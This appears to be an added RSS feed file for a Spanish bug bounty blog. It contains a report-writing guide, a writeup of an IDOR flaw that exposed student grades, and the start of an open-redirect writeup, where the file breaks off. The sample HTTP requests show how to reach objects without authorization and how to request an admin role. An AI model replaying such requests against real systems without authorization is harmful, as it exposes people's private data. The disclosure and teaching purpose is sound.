@@ -1,0 +1,1384 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/" xmlns:dc="http://purl.org/dc/elements/1.1/">
+  <channel>
+    <title>Hugo Sánchez Zaya (wbossw) — Bug Bounty Hunter &amp; Pentester</title>
+    <link>https://wbossw.github.io/</link>
+    <description>Hugo Sánchez Zaya (wbossw), Bug Bounty Hunter y Pentester especializado en seguridad web, APIs, Web3 y sistemas. Writeups de vulnerabilidades, metodología y divulgación responsable.</description>
+    <language>es-ES</language>
+    <copyright>© 2026 Hugo Sánchez Zaya</copyright>
+    <managingEditor>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</managingEditor>
+    <webMaster>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</webMaster>
+    <generator>portfolio-security · generador estático propio</generator>
+    <lastBuildDate>Sun, 20 Dec 2026 00:00:00 GMT</lastBuildDate>
+    <ttl>60</ttl>
+    <atom:link href="https://wbossw.github.io/rss.xml" rel="self" type="application/rss+xml"/>
+    <item>
+      <title>Cómo escribo un reporte que se entiende (y se paga): guía, plantilla y checklist</title>
+      <link>https://wbossw.github.io/posts/metodologia-reporte-que-se-entiende/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/posts/metodologia-reporte-que-se-entiende/</guid>
+      <pubDate>Tue, 15 Sep 2026 00:00:00 GMT</pubDate>
+      <dc:date>2026-12-20T00:00:00.000Z</dc:date>
+      <description>Un buen hallazgo con un mal reporte es un hallazgo que nadie entiende (y que no se paga). Esta es la estructura, la plantilla y el checklist que uso para que triaje, desarrollo y dirección entiendan el impacto desde el primer minuto.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Metodología</category>
+      <category>Metodología</category>
+      <category>Reporting</category>
+      <category>Bug Bounty</category>
+      <category>Writeups</category>
+      <dc:subject>Baja · Metodología</dc:subject>
+      <content:encoded><![CDATA[<h2 id="por-que-importa-el-reporte"><a class="heading-anchor" href="#por-que-importa-el-reporte" aria-hidden="true" tabindex="-1">#</a>Por qué importa el reporte</h2>
+<p>Un bug bounty no se cobra cuando encuentras el fallo, sino cuando otra persona entiende por qué es grave y puede reproducirlo. El reporte es el producto que entregas: el hallazgo existe, pero si no se entiende, no se puede validar, priorizar ni arreglar.</p>
+<p>El triaje lee decenas de reportes al día. Si en los primeros treinta segundos no queda claro qué ocurre, a quién afecta y cómo comprobarlo, lo más probable es que la severidad baje, que lleguen preguntas de aclaración o que el reporte se quede aparcado. Un buen reporte no es el que usa más palabras técnicas, sino el que permite a otra persona llegar al mismo resultado que tú sin esfuerzo.</p>
+<p>Además, la calidad del reporte tiene un efecto más allá de ese envío: acelera el arreglo, reduce las idas y vueltas con el equipo y construye reputación para futuros hallazgos.</p>
+<h2 id="piensa-en-quien-te-lee"><a class="heading-anchor" href="#piensa-en-quien-te-lee" aria-hidden="true" tabindex="-1">#</a>Piensa en quién te lee</h2>
+<p>Un mismo reporte lo leen personas con objetivos distintos:</p>
+<ul>
+<li><strong>Triaje:</strong> necesita saber si está en alcance, si se reproduce y qué severidad tiene.</li>
+<li><strong>Desarrollo:</strong> necesita entender dónde está el fallo, cuál es la causa raíz y cómo corregirlo.</li>
+<li><strong>Negocio o dirección:</strong> necesita saber qué datos, cuentas o procesos están en riesgo y con qué urgencia.</li>
+</ul>
+<p>Escribe para los tres: impacto arriba, detalle técnico después y lenguaje claro en todo el documento. Si una persona no técnica puede entender el resumen y una persona técnica puede reproducir la PoC, el reporte está bien construido.</p>
+<h2 id="antes-de-escribir-ordena-el-hallazgo"><a class="heading-anchor" href="#antes-de-escribir-ordena-el-hallazgo" aria-hidden="true" tabindex="-1">#</a>Antes de escribir: ordena el hallazgo</h2>
+<p>Antes de abrir el formulario, dedica unos minutos a dejar claro lo esencial:</p>
+<ul>
+<li><strong>Un hallazgo por reporte.</strong> Si has encontrado dos fallos distintos, envíalos por separado. Mezclarlos diluye el impacto del más importante y complica el seguimiento.</li>
+<li><strong>Reproduce desde cero.</strong> Comprueba que los pasos funcionan en una sesión limpia y que no dependen de algo que no has explicado.</li>
+<li><strong>Define el impacto máximo demostrado.</strong> Distingue entre lo que has comprobado y lo que podría derivarse en teoría. Las hipótesis son útiles, pero deben presentarse como tales.</li>
+<li><strong>Revisa el alcance y las reglas del programa.</strong> Un hallazgo fuera de alcance, o que afecta a datos de terceros, puede invalidar todo el trabajo.</li>
+<li><strong>Prepara evidencia limpia.</strong> Capturas recortadas, peticiones redactadas y datos de prueba propios. La evidencia debe demostrar el fallo sin exponer información sensible.</li>
+</ul>
+<h2 id="estructura-recomendada"><a class="heading-anchor" href="#estructura-recomendada" aria-hidden="true" tabindex="-1">#</a>Estructura recomendada</h2>
+<h3 id="1-titulo-con-impacto"><a class="heading-anchor" href="#1-titulo-con-impacto" aria-hidden="true" tabindex="-1">#</a>1. Título con impacto</h3>
+<p>Mal: <code>XSS en profile</code>.</p>
+<p>Bien: <code>Stored XSS en el nombre de perfil ejecuta JavaScript en el panel de soporte (takeover de administradores)</code>.</p>
+<p>El título debe decir <strong>qué</strong>, <strong>dónde</strong> y <strong>a quién afecta</strong>. Si solo describe la técnica, quien lo lee tiene que abrir el reporte para descubrir si es grave o no.</p>
+<h3 id="2-resumen-en-tres-frases"><a class="heading-anchor" href="#2-resumen-en-tres-frases" aria-hidden="true" tabindex="-1">#</a>2. Resumen en tres frases</h3>
+<ul>
+<li>Qué es el fallo.</li>
+<li>Quién puede explotarlo y qué necesita.</li>
+<li>Cuál es el impacto máximo demostrado.</li>
+</ul>
+<p>Este resumen debe poder leerse de forma aislada. Si el triaje solo leyera estas tres frases, debería entender por qué el reporte merece atención.</p>
+<h3 id="3-pasos-para-reproducir"><a class="heading-anchor" href="#3-pasos-para-reproducir" aria-hidden="true" tabindex="-1">#</a>3. Pasos para reproducir</h3>
+<p>Numerados, con una sola acción por paso y con el mínimo de cuentas posible. Empieza indicando las precondiciones: rol necesario, estado de la cuenta, cabeceras especiales, región o configuración concreta.</p>
+<p>Evita pasos vagos como «entrar en la aplicación y manipular la petición». Escribe la petición exacta, el valor que se cambia y el resultado que se observa en cada punto. Si algo es crítico para la reproducción, indícalo al principio y no lo escondas al final.</p>
+<h3 id="4-poc"><a class="heading-anchor" href="#4-poc" aria-hidden="true" tabindex="-1">#</a>4. PoC</h3>
+<p>Una petición HTTP completa o un script corto valen más que un párrafo:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">POST</span> <span class="hljs-string">/api/v2/invites/accept</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>api.example.test
+<span class="hljs-attribute">Authorization</span><span class="hljs-punctuation">: </span>Bearer &lt;token_invitado&gt;
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/json
+
+<span class="language-json"><span class="hljs-punctuation">{</span><span class="hljs-attr">&quot;inviteToken&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;&lt;token&gt;&quot;</span><span class="hljs-punctuation">,</span><span class="hljs-attr">&quot;role&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;admin&quot;</span><span class="hljs-punctuation">}</span></span>
+</code></pre>
+</div><p>Si el impacto es visual, añade un vídeo corto o una secuencia de capturas numeradas. Si es lógico, una tabla de «antes / después» o la respuesta del servidor funcionan muy bien. Redacta cookies, tokens y datos personales antes de adjuntar cualquier evidencia.</p>
+<h3 id="5-impacto-real"><a class="heading-anchor" href="#5-impacto-real" aria-hidden="true" tabindex="-1">#</a>5. Impacto real</h3>
+<p>No escribas «puede comprometer la seguridad». Explica qué datos, qué cuentas y qué acciones concretas quedan expuestas. Si puedes cuantificarlo («cualquier usuario registrado», «todas las organizaciones», «sin autenticación»), mejor.</p>
+<p>Separa lo demostrado de lo potencial. Un impacto claro y acotado convence más que una lista de consecuencias imaginarias.</p>
+<h3 id="6-severidad-propuesta"><a class="heading-anchor" href="#6-severidad-propuesta" aria-hidden="true" tabindex="-1">#</a>6. Severidad propuesta</h3>
+<p>Si el programa lo permite, propone una severidad y justifícala con el vector CVSS o con el impacto de negocio. Explica qué métrica domina el resultado y, si discrepas de la clasificación del programa, argumenta con datos en lugar de con adjetivos.</p>
+<p>No infles la severidad: una estimación honesta y bien razonada genera más confianza que un «crítico» sin demostración.</p>
+<h3 id="7-remediacion-sugerida"><a class="heading-anchor" href="#7-remediacion-sugerida" aria-hidden="true" tabindex="-1">#</a>7. Remediación sugerida</h3>
+<p>Sé concreto pero no condescendiente. Una o dos recomendaciones técnicas bien argumentadas ayudan al equipo y demuestran que entiendes el contexto. Explica la causa raíz del fallo y, si conoces la arquitectura, propone una corrección aplicable en lugar de una lista genérica de buenas prácticas.</p>
+<h3 id="8-notas-y-alcance"><a class="heading-anchor" href="#8-notas-y-alcance" aria-hidden="true" tabindex="-1">#</a>8. Notas y alcance</h3>
+<p>Qué has probado, qué no y qué datos has tocado. Si usaste una cuenta propia y un registro de prueba, dilo. Si no llegaste a acceder a datos de terceros, indícalo también. Esto reduce la fricción del triaje y genera confianza.</p>
+<h2 id="cuida-la-evidencia"><a class="heading-anchor" href="#cuida-la-evidencia" aria-hidden="true" tabindex="-1">#</a>Cuida la evidencia</h2>
+<p>La evidencia es tan importante como la explicación. Antes de adjuntarla, revisa que:</p>
+<ul>
+<li>No aparezcan datos de terceros, documentos reales ni información personal.</li>
+<li>Los tokens de sesión, cookies y claves estén redactados o sustituidos por marcadores.</li>
+<li>Las capturas estén recortadas y señalicen el elemento relevante.</li>
+<li>Las fechas, cuentas y entornos utilizados estén indicados.</li>
+<li>Si publicas un writeup más adelante, el dominio y los identificadores reales estén anonimizados.</li>
+</ul>
+<h2 id="checklist-antes-de-enviar"><a class="heading-anchor" href="#checklist-antes-de-enviar" aria-hidden="true" tabindex="-1">#</a>Checklist antes de enviar</h2>
+<ul>
+<li><input disabled="" type="checkbox" aria-hidden="true"> Otra persona podría reproducirlo sin preguntarte nada.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> El impacto está en las primeras líneas.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> El título describe el impacto, no solo la técnica.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> Hay un solo hallazgo principal.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> Los pasos son deterministas y las precondiciones están claras.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> La PoC funciona y no contiene tokens reales.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> No hay datos de terceros en la evidencia.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> Las capturas están recortadas y se entiende qué señalan.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> La severidad propuesta está justificada con CVSS o con impacto de negocio.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> La remediación es concreta y aplicable.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> El alcance y lo que no se probó están claros.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> He releído el reporte en voz alta: si suena a plantilla, lo reescribo.</li>
+</ul>
+<h2 id="plantilla-en-markdown"><a class="heading-anchor" href="#plantilla-en-markdown" aria-hidden="true" tabindex="-1">#</a>Plantilla en Markdown</h2>
+<div class="code-block" data-lang="markdown">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">markdown</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-markdown"><span class="hljs-strong">**Título:**</span> <span class="language-xml">&lt;qué, dónde y a quién afecta&gt;</span>
+
+<span class="hljs-section">## Resumen</span>
+<span class="language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">qué</span> <span class="hljs-attr">es</span>, <span class="hljs-attr">quién</span> <span class="hljs-attr">lo</span> <span class="hljs-attr">explota</span> <span class="hljs-attr">y</span> <span class="hljs-attr">cuál</span> <span class="hljs-attr">es</span> <span class="hljs-attr">el</span> <span class="hljs-attr">impacto</span> <span class="hljs-attr">máximo</span> <span class="hljs-attr">demostrado</span>&gt;</span></span>
+
+<span class="hljs-section">## Precondiciones</span>
+<span class="hljs-bullet">-</span> <span class="language-xml">&lt;rol, cuenta, cabecera, configuración o estado necesario&gt;</span>
+
+<span class="hljs-section">## Pasos para reproducir</span>
+<span class="hljs-bullet">1.</span> ...
+<span class="hljs-bullet">2.</span> ...
+<span class="hljs-bullet">3.</span> ...
+
+<span class="hljs-section">## PoC</span>
+<span class="language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">request</span> / <span class="hljs-attr">script</span> / <span class="hljs-attr">vídeo</span> / <span class="hljs-attr">tabla</span> <span class="hljs-attr">antes-después</span>&gt;</span></span>
+
+<span class="hljs-section">## Impacto</span>
+<span class="language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">datos</span> <span class="hljs-attr">afectados</span>, <span class="hljs-attr">cuentas</span>, <span class="hljs-attr">acciones</span> <span class="hljs-attr">posibles</span> <span class="hljs-attr">y</span> <span class="hljs-attr">alcance</span> <span class="hljs-attr">real</span>&gt;</span></span>
+
+<span class="hljs-section">## Severidad propuesta</span>
+<span class="language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">severidad</span> <span class="hljs-attr">y</span> <span class="hljs-attr">justificación</span> <span class="hljs-attr">con</span> <span class="hljs-attr">CVSS</span> <span class="hljs-attr">o</span> <span class="hljs-attr">impacto</span> <span class="hljs-attr">de</span> <span class="hljs-attr">negocio</span>&gt;</span></span>
+
+<span class="hljs-section">## Remediación sugerida</span>
+<span class="hljs-bullet">-</span> <span class="language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">causa</span> <span class="hljs-attr">raíz</span> <span class="hljs-attr">y</span> <span class="hljs-attr">corrección</span> <span class="hljs-attr">concreta</span>&gt;</span></span>
+
+<span class="hljs-section">## Notas y alcance</span>
+<span class="language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">cuentas</span> <span class="hljs-attr">usadas</span>, <span class="hljs-attr">fechas</span>, <span class="hljs-attr">datos</span> <span class="hljs-attr">tocados</span> <span class="hljs-attr">y</span> <span class="hljs-attr">lo</span> <span class="hljs-attr">que</span> <span class="hljs-attr">no</span> <span class="hljs-attr">se</span> <span class="hljs-attr">probó</span>&gt;</span></span>
+</code></pre>
+</div><h2 id="errores-que-intento-evitar"><a class="heading-anchor" href="#errores-que-intento-evitar" aria-hidden="true" tabindex="-1">#</a>Errores que intento evitar</h2>
+<div class="table-scroll"><table>
+<thead>
+<tr>
+<th>Error</th>
+<th>Consecuencia</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Explicar la teoría antes del bug</td>
+<td>El triaje se pierde</td>
+</tr>
+<tr>
+<td>Capturas enormes sin recortar</td>
+<td>No se ve el detalle importante</td>
+</tr>
+<tr>
+<td>«Podría ser crítico» sin demostrarlo</td>
+<td>Severidad rebajada</td>
+</tr>
+<tr>
+<td>Reportar varios bugs menores juntos</td>
+<td>Se pierde el hallazgo bueno</td>
+</tr>
+<tr>
+<td>No indicar el alcance de las pruebas</td>
+<td>Fricción y dudas del programa</td>
+</tr>
+<tr>
+<td>Inflar la severidad sin justificación</td>
+<td>Pérdida de credibilidad</td>
+</tr>
+<tr>
+<td>Pasos ambiguos o no deterministas</td>
+<td>El equipo no puede reproducirlo</td>
+</tr>
+<tr>
+<td>Copiar y pegar el mismo reporte</td>
+<td>Se nota, y resta credibilidad</td>
+</tr>
+<tr>
+<td>Responder al triaje con prisas o a la defensiva</td>
+<td>El reporte se estanca</td>
+</tr>
+</tbody></table></div>
+<h2 id="despues-de-enviar-triaje-y-seguimiento"><a class="heading-anchor" href="#despues-de-enviar-triaje-y-seguimiento" aria-hidden="true" tabindex="-1">#</a>Después de enviar: triaje y seguimiento</h2>
+<p>Enviar el reporte no termina el trabajo. Durante el triaje pueden pedirte una aclaración, una captura adicional o una versión más limpia de la PoC. Responder rápido, con datos concretos y sin defender el hallazgo con agresividad suele marcar la diferencia.</p>
+<p>Si el reporte se cierra como duplicado o fuera de alcance, pide con calma la referencia o la explicación correspondiente. Si descubres un impacto nuevo mientras tanto, actualiza el reporte con evidencia en lugar de abrir otro hilo. La comunicación profesional también forma parte de la calidad del trabajo.</p>
+<h2 id="conclusion"><a class="heading-anchor" href="#conclusion" aria-hidden="true" tabindex="-1">#</a>Conclusión</h2>
+<p>El reporte es parte del trabajo, no un trámite posterior. Escribirlo bien no solo aumenta las probabilidades de que lo acepten: también hace que el arreglo llegue antes, reduce el desgaste del triaje y hace que el equipo te recuerde para la próxima.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Broken Access Control en el perfil del alumno: exportar calificaciones y progreso sin permiso</title>
+      <link>https://wbossw.github.io/posts/bac-exportar-calificaciones-alumnos/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/posts/bac-exportar-calificaciones-alumnos/</guid>
+      <pubDate>Thu, 10 Sep 2026 00:00:00 GMT</pubDate>
+      
+      <description>La interfaz ocultaba los botones de exportación a los docentes que no tenían matrícula del alumno, pero el backend respondía igualmente a la petición directa. Cualquier docente podía descargar notas y progreso de vídeos de alumnos ajenos.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Web</category>
+      <category>Broken Access Control</category>
+      <category>IDOR</category>
+      <category>BOLA</category>
+      <category>Bug Bounty</category>
+      <dc:subject>Media · Web</dc:subject>
+      <content:encoded><![CDATA[<h2 id="resumen-ejecutivo"><a class="heading-anchor" href="#resumen-ejecutivo" aria-hidden="true" tabindex="-1">#</a>Resumen ejecutivo</h2>
+<p>La plataforma educativa permite a los docentes consultar el perfil de sus alumnos y exportar sus calificaciones y su progreso en los vídeos. La interfaz decide qué botones mostrar según la relación entre el docente y el alumno: si el docente no tiene matrícula en esa asignatura o grupo, los botones de exportar no aparecen.</p>
+<p>El backend no aplicaba esa misma regla. Las rutas de exportación respondían a cualquier docente autenticado que conociera (o adivinara) el identificador del alumno, devolviendo el archivo con las notas y el progreso aunque no existiera ninguna relación entre ambos. Es un fallo de control de acceso a nivel de objeto (BOLA/IDOR): la autorización vivía solo en la interfaz.</p>
+<h2 id="contexto"><a class="heading-anchor" href="#contexto" aria-hidden="true" tabindex="-1">#</a>Contexto</h2>
+<ul>
+<li><strong>Objetivo:</strong> plataforma educativa con perfiles de alumnos, calificaciones y seguimiento de vídeos.</li>
+<li><strong>Endpoints implicados:</strong><ul>
+<li><code>/perfil/{alumno}/exportar/calificaciones/</code></li>
+<li><code>/perfil/{alumno}/exportar/progreso-videos/</code></li>
+</ul>
+</li>
+<li><strong>Autenticación:</strong> cuenta de docente; no se requiere ningún rol de administrador.</li>
+<li><strong>Alcance:</strong> cuentas de docente y alumnos de laboratorio; no se descargaron datos de alumnos reales.</li>
+</ul>
+<h2 id="reconocimiento"><a class="heading-anchor" href="#reconocimiento" aria-hidden="true" tabindex="-1">#</a>Reconocimiento</h2>
+<p>Al revisar el perfil de un alumno con una cuenta de docente que no tenía relación con él, la interfaz mostraba la información básica pero no los botones de exportar. Esa ausencia es una señal: el frontend sabe que el docente no debería exportar, pero la pregunta es si el servidor también lo sabe.</p>
+<p>Con el proxy abierto se localizaron las peticiones que genera un docente con permisos al pulsar los botones de exportación. Las rutas seguían un patrón muy claro:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/perfil/alumno1/exportar/calificaciones/</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>&lt;sesión del docente&gt;
+</code></pre>
+</div><div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/perfil/alumno1/exportar/progreso-videos/</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>&lt;sesión del docente&gt;
+</code></pre>
+</div><p>El nombre del alumno viaja directamente en la ruta. Si el backend no vuelve a comprobar la matrícula en cada petición, basta con cambiar el identificador.</p>
+<h2 id="prueba-de-concepto"><a class="heading-anchor" href="#prueba-de-concepto" aria-hidden="true" tabindex="-1">#</a>Prueba de concepto</h2>
+<h3 id="1-preparar-dos-cuentas"><a class="heading-anchor" href="#1-preparar-dos-cuentas" aria-hidden="true" tabindex="-1">#</a>1. Preparar dos cuentas</h3>
+<p>Se utilizó una cuenta de docente sin alumnos asignados y un alumno de laboratorio con calificaciones y progreso de vídeo registrados. El docente no tenía matrícula ni relación con ese alumno.</p>
+<h3 id="2-intentar-la-exportacion-desde-la-interfaz"><a class="heading-anchor" href="#2-intentar-la-exportacion-desde-la-interfaz" aria-hidden="true" tabindex="-1">#</a>2. Intentar la exportación desde la interfaz</h3>
+<p>Al abrir el perfil del alumno con la cuenta de docente, los botones de exportar no estaban disponibles. La interfaz bloquea la acción correctamente.</p>
+<h3 id="3-llamar-directamente-al-endpoint"><a class="heading-anchor" href="#3-llamar-directamente-al-endpoint" aria-hidden="true" tabindex="-1">#</a>3. Llamar directamente al endpoint</h3>
+<p>Se envió la petición de exportación directamente con la sesión del docente, saltándose la interfaz:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/perfil/alumno1/exportar/calificaciones/</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>&lt;sesión del docente&gt;
+<span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>*/*
+</code></pre>
+</div><div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/perfil/alumno1/exportar/progreso-videos/</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>&lt;sesión del docente&gt;
+<span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>*/*
+</code></pre>
+</div><h3 id="4-observar-la-respuesta"><a class="heading-anchor" href="#4-observar-la-respuesta" aria-hidden="true" tabindex="-1">#</a>4. Observar la respuesta</h3>
+<p>El servidor devolvió el archivo de exportación con las calificaciones del alumno y con su progreso de vídeos. No hubo comprobación de matrícula ni de permisos: la única barrera era que el botón no aparecía en la interfaz.</p>
+<p><strong>Resultado esperado:</strong> <code>403 Forbidden</code> cuando el docente no tiene relación con el alumno.</p>
+<p><strong>Resultado obtenido:</strong> <code>200 OK</code> con el archivo de calificaciones y el de progreso de vídeos de un alumno ajeno.</p>
+<h2 id="por-que-funciono"><a class="heading-anchor" href="#por-que-funciono" aria-hidden="true" tabindex="-1">#</a>¿Por qué funcionó?</h2>
+<ul>
+<li>El control de acceso se aplicaba solo en la interfaz, que ocultaba los botones según la relación docente-alumno.</li>
+<li>El backend no verificaba la autorización a nivel de objeto en las rutas de exportación.</li>
+<li>Los identificadores de alumno eran predecibles y aparecían en la propia URL.</li>
+<li>Las rutas de exportación no distinguían entre docentes con matrícula y docentes sin ella.</li>
+</ul>
+<h2 id="impacto"><a class="heading-anchor" href="#impacto" aria-hidden="true" tabindex="-1">#</a>Impacto</h2>
+<ul>
+<li>Acceso no autorizado a las calificaciones de alumnos de otros docentes o grupos.</li>
+<li>Acceso no autorizado al progreso de vídeos y al seguimiento académico de esos alumnos.</li>
+<li>Exposición de datos académicos y personales protegidos por normativas de protección de datos.</li>
+<li>Posibilidad de enumerar alumnos cambiando el identificador de la ruta.</li>
+<li>Impacto en la confidencialidad; no se modificaron ni eliminaron datos.</li>
+</ul>
+<p>Clasificación: <strong>Media</strong> (CVSS 4.0 · 6.9). El acceso requiere una cuenta de docente, pero no interacción de la víctima ni privilegios especiales.</p>
+<h2 id="remediacion"><a class="heading-anchor" href="#remediacion" aria-hidden="true" tabindex="-1">#</a>Remediación</h2>
+<ol>
+<li><strong>Autorización a nivel de objeto:</strong> comprobar en el servidor, en cada petición de exportación, que el docente tiene matrícula o permiso explícito sobre el alumno.</li>
+<li><strong>No confiar en la interfaz:</strong> ocultar un botón no es un control de seguridad; la misma comprobación debe aplicarse en el backend.</li>
+<li><strong>Identificadores opacos:</strong> usar UUID u otro identificador no secuencial para dificultar la enumeración.</li>
+<li><strong>Respuesta uniforme:</strong> devolver <code>403</code> o <code>404</code> genéricos cuando no exista relación con el alumno.</li>
+<li><strong>Auditoría y rate limiting:</strong> registrar las exportaciones y limitar su frecuencia por usuario para detectar patrones anómalos.</li>
+</ol>
+<h2 id="lecciones-aprendidas"><a class="heading-anchor" href="#lecciones-aprendidas" aria-hidden="true" tabindex="-1">#</a>Lecciones aprendidas</h2>
+<p>Cuando una acción desaparece de la interfaz según el rol o la relación entre usuarios, suele ser porque el equipo ya sabe que no todos deberían hacerla. La pregunta correcta es si el servidor aplica la misma regla cuando la petición llega directamente. En este caso no lo hacía, y la diferencia entre &quot;no veo el botón&quot; y &quot;no puedo exportar&quot; era solo una línea de HTML.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Open redirect en el login mediante redirect_to: phishing con el dominio legítimo</title>
+      <link>https://wbossw.github.io/posts/open-redirect-redirect-to-login/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/posts/open-redirect-redirect-to-login/</guid>
+      <pubDate>Mon, 07 Sep 2026 00:00:00 GMT</pubDate>
+      
+      <description>El parámetro redirect_to del inicio de sesión aceptaba cualquier URL externa. Tras autenticarse correctamente, la víctima acababa en un dominio controlado por el atacante, con el enlace de partida apuntando al sitio legítimo.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Web</category>
+      <category>Open Redirect</category>
+      <category>Bug Bounty</category>
+      <category>OWASP</category>
+      <category>Web</category>
+      <dc:subject>Media · Web</dc:subject>
+      <content:encoded><![CDATA[<h2 id="resumen-ejecutivo"><a class="heading-anchor" href="#resumen-ejecutivo" aria-hidden="true" tabindex="-1">#</a>Resumen ejecutivo</h2>
+<p>El endpoint de inicio de sesión acepta un parámetro <code>redirect_to</code> para devolver al usuario a la página que estaba visitando. El valor no se validaba: si se enviaba una URL externa, tras completar la autenticación el navegador redirigía automáticamente a ese dominio.</p>
+<p>Por sí solo parece un fallo menor, pero un enlace que empieza por el dominio legítimo y acaba en una página controlada por el atacante es material perfecto para phishing y para encadenar otros ataques.</p>
+<h2 id="contexto"><a class="heading-anchor" href="#contexto" aria-hidden="true" tabindex="-1">#</a>Contexto</h2>
+<ul>
+<li><strong>Objetivo:</strong> portal de acceso con inicio de sesión para ciudadanos.</li>
+<li><strong>Endpoint:</strong> <code>/login/?redirect_to=&lt;destino&gt;</code>.</li>
+<li><strong>Autenticación:</strong> cuenta válida; la redirección ocurre después de un login correcto.</li>
+<li><strong>Alcance:</strong> cuenta de prueba propia; el destino externo utilizado fue un dominio de laboratorio.</li>
+</ul>
